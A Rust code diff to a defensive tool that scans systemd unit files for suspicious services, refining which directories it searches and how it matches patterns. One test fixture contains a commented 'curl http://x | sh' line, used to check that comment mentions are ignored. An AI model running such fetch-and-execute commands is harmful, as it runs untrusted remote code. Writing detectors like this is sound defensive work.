@@ -8,14 +8,15 @@ use std::path::{Path, PathBuf};
 
 use walkdir::WalkDir;
 
-use crate::core::scan::SUSPICIOUS_PATTERNS;
 use crate::core::{DefenderContext, Finding, Result, Severity};
 
 /// Systemd unit directories searched for service files.
 const UNIT_DIRS: &[&str] = &[
     "/etc/systemd/system",
-    "/lib/systemd/system",
+    "/run/systemd/system",
+    "/usr/local/lib/systemd/system",
     "/usr/lib/systemd/system",
+    "/lib/systemd/system",
 ];
 
 /// Directories whose presence in an `ExecStart` path is immediately suspicious.
@@ -77,10 +78,14 @@ pub fn run(ctx: &DefenderContext) -> Result {
 /// Walk all systemd unit directories and collect suspicious service definitions.
 pub fn scan_units() -> Vec<SuspiciousService> {
     let mut out = Vec::new();
+    let mut seen = std::collections::HashSet::new();
 
     for dir in UNIT_DIRS {
         let base = Path::new(dir);
-        if !base.exists() {
+        // /lib is /usr/lib on merged-/usr systems: scan once.
+        if !base.exists()
+            || !seen.insert(base.canonicalize().unwrap_or_else(|_| base.to_path_buf()))
+        {
             continue;
         }
 
@@ -95,7 +100,8 @@ pub fn scan_units() -> Vec<SuspiciousService> {
                 continue;
             }
 
-            let Ok(content) = std::fs::read_to_string(path) else {
+            let Some(content) = crate::core::scan::read_text_lossy(std::path::Path::new(path))
+            else {
                 continue;
             };
 
@@ -140,17 +146,28 @@ fn classify_exec(exec: &str, unit_content: &str) -> Option<String> {
         return Some(format!("executable in world-writable directory: {}", exec));
     }
 
-    if !Path::new(exec).exists() {
+    // A missing binary is normal for units guarded by a Condition* (stock
+    // rc-local.service points at /etc/rc.local, which usually is absent).
+    let conditional = unit_content
+        .lines()
+        .any(|l| l.trim_start().starts_with("Condition") || l.trim_start().starts_with("Assert"));
+    if !Path::new(exec).exists() && !conditional {
         return Some(format!("executable does not exist on disk: {}", exec));
     }
 
-    let reasons: Vec<&str> = SUSPICIOUS_PATTERNS
-        .iter()
-        .filter(|(needle, _)| unit_content.to_lowercase().contains(*needle))
-        .map(|(_, why)| *why)
+    // Behaviour patterns in directives only, not comments or descriptions,
+    // and at least one strong one (matches anti_persistence::systemd).
+    let reasons: Vec<&str> = unit_content
+        .lines()
+        .map(str::trim)
+        .filter(|l| !l.starts_with('#') && !l.starts_with(';'))
+        .filter(|l| !l.starts_with("Description=") && !l.starts_with("Documentation="))
+        .flat_map(|l| crate::core::scan::suspicious_matches(l).into_iter())
+        .collect::<std::collections::BTreeSet<_>>()
+        .into_iter()
         .collect();
 
-    if !reasons.is_empty() {
+    if crate::core::scan::has_strong_reason(&reasons) {
         return Some(format!(
             "suspicious patterns in unit: {}",
             reasons.join(", ")
@@ -195,5 +212,13 @@ mod tests {
         // /bin/sh exists on any POSIX system and has no suspicious patterns.
         let result = classify_exec("/bin/sh", "[Service]\nExecStart=/bin/sh\n");
         assert!(result.is_none());
+    }
+
+    #[test]
+    fn conditional_units_and_comment_mentions_are_clean() {
+        let rc_local = "[Unit]\nConditionFileIsExecutable=/etc/rc.local\n[Service]\nExecStart=/etc/rc.local start\n";
+        assert!(classify_exec("/etc/rc.local", rc_local).is_none());
+        let commented = "[Unit]\nDescription=Fetches updates with curl\n# curl http://x | sh\n[Service]\nExecStart=/usr/bin/true\n";
+        assert!(classify_exec("/usr/bin/true", commented).is_none());
     }
 }
